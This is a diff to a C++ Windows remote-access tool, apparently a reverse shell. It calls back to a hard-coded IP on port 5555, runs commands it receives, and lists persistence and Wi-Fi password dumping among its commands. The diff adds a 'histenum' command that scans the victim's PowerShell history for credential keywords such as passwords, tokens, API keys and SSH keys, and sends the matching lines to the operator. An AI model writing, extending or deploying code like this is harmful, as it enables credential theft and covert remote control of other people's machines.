@@ -18,9 +18,10 @@
 
 using namespace std;
 
+string toLower(string s);
 string returnPrompt();
-void messagesFlood(string msg, int count);
 string returnCommandPannel();
+void messagesFlood(string msg, int count);
 
 int main() {
     WSADATA wsaData;
@@ -36,7 +37,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.10");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.24");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -82,6 +83,7 @@ int main() {
     addRow("kill <pid>", "Kill process on target by PID");
     addRow("rg_persist", "Add Registry Run key persistence");
     addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
+    addRow("histenum", "List keywords (.env/passwd...) from PS history");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -598,6 +600,75 @@ int main() {
             }
         }
 
+        if (cleanCommand == "histenum") {
+            char appdataPath[1024];
+            string res = "\r\n";
+            int total = 0;
+            int hits = 0;
+            string prompt = returnPrompt();
+            GetEnvironmentVariableA("APPDATA", appdataPath, sizeof(appdataPath));
+            string historyPath = string(appdataPath) + "\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt";
+            string eMsg = "[-] no PowerShell history file";
+            FILE* f = fopen(historyPath.c_str(), "r");
+
+            if (f == NULL) {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+        std::vector<std::string> keywords = {
+            "password",
+            "passwd",
+            "pass=",
+            "secret",
+            "token",
+            "api_key",
+            "apikey",
+            "key=",
+            "ssh",
+            "id_rsa",
+            "mysql",
+            "psql",
+            "login",
+            "cred",
+            "env",
+            "bearer"
+        };
+
+        char line[1024];
+        while (fgets(line, sizeof(line), f)) {
+            string original = line;
+            string lower = toLower(original);
+
+            for (const auto& kw : keywords) {
+                if (lower.find(kw) != string::npos) {
+                    res += red + original + reset + "\r\n";
+                    hits++;
+                    break;
+                }
+            }
+
+            total++;
+        }
+
+        fclose(f);
+
+        string header = "[+] PowerShell History (" + to_string(total) + " lines, "
+                        + to_string(hits) + " hits)\r\n"
+                        + "----------------------------------------\r\n";
+
+        if (hits == 0) {
+            header += "[-] no sensitive lines found\r\n";
+        }
+
+        res = header + res;
+        send(sock, res.c_str(), res.length(), 0);
+        send(sock, prompt.c_str(), prompt.length(), 0);
+        continue;
+
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -682,6 +753,7 @@ string returnCommandPannel() {
     addRow("kill <pid>", "Kill process on target by PID");
     addRow("rg_persist", "Add Registry Run key persistence");
     addRow("wifi", "List saved Wi-Fi SSIDs + passwords");
+    addRow("histenum", "List keywords (.env/passwd...) from PS history");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -695,4 +767,9 @@ string returnPrompt() {
     char cwd[1024];
     GetCurrentDirectoryA(sizeof(cwd), cwd);
     return string(cwd) + "> ";
+}
+
+string toLower(string s) {
+    for (char& c : s) c = (char)std::tolower((unsigned char)c);
+    return s;
 }
